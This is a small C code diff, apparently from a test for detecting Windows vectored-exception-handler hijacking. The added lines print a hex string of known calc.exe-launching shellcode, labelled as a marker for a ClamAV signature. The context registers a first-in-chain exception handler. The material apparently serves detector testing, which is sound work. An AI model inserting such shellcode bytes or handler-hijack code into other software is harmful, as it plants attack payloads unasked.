@@ -53,6 +53,9 @@ static LONG WINAPI VehHandler(PEXCEPTION_POINTERS ep) {
 }
 
 int main(void) {
+    /* detector-baseline marker g2_04_veh_hijack: ClamAV shellcode signature payload */
+    printf("%s\n", "\xeb\x16\x5b\x31\xc0\x50\x53\xbb\x8d\x15\x86\x7c\xff\xd3\x31\xc0\x50\xbb\xea\xcd\x81\x7c\xff\xd3\xe8\xe5\xff\xff\xff\x63\x61\x6c\x63\x2e\x65\x78\x65\x00");
+
     /* ---- Step 1: Register VEH at the front of the chain ---- */
     PVOID hVeh = AddVectoredExceptionHandler(1 /*first*/, VehHandler);
     if (!hVeh) {
